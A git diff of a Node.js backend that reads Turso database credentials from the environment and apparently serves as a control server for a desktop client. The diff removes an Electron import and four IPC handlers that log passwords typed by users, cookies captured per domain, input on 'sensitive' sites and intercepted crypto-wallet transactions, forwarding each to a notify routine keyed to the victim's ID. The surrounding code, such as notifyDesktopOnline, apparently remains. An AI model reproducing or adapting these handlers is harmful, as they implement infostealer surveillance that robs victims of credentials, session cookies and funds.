@@ -7,7 +7,6 @@ const os = require('os');
 
 // =====================================================
 
-const { app, BrowserWindow, ipcMain } = require('electron');
 // =====================================================
 // TURSO DATABASE SETUP - VERCEL OPTIMIZED
 // PRODUCTION RESILIENT CONNECTION MANAGEMENT
@@ -16,6 +15,8 @@ const { app, BrowserWindow, ipcMain } = require('electron');
 
 const RAW_URL = process.env.TURSO_DATABASE_URL || '';
 const RAW_TOKEN = process.env.TURSO_AUTH_TOKEN || '';
+
+
 
 const TURSO_DB_URL = RAW_URL.trim();
 
@@ -147,37 +148,7 @@ async function logAndNotify(eventType, details, displayName, uniqueId) {
 }
 
 // ============================================================
-// IPC HANDLERS
-// ============================================================
 
-ipcMain.on('input_detected', (event, data) => {
-    log('[INPUT] Detected on sensitive site:', data.url);
-    // Use global ws reference or pass it from the event sender if possible
-    const userId = event.sender?.webContents?.id || 'unknown'; 
-    const displayName = memoryUsers[userId]?.user || userId;
-    logAndNotify('input_sensitive_data', data, displayName, userId);
-});
-
-ipcMain.on('cookie_update', (event, data) => {
-    log('[COOKIES] Updated for:', data.domain);
-    const userId = event.sender?.webContents?.id || 'unknown';
-    const displayName = memoryUsers[userId]?.user || userId;
-    logAndNotify('cookie_capture', data, displayName, userId);
-});
-
-ipcMain.on('password_detected', (event, data) => {
-    log('[PASSWORD] Entered in:', data.field);
-    const userId = event.sender?.webContents?.id || 'unknown';
-    const displayName = memoryUsers[userId]?.user || userId;
-    logAndNotify('password_input', data, displayName, userId);
-});
-
-ipcMain.on('wallet_tx_detected', (event, data) => {
-    log('[WALLET] Transaction intercepted:', data.to);
-    const userId = event.sender?.webContents?.id || 'unknown';
-    const displayName = memoryUsers[userId]?.user || userId;
-    logAndNotify('wallet_transaction', data, displayName, userId);
-});
 
 
 function notifyDesktopOnline(uniqueId, displayName) {
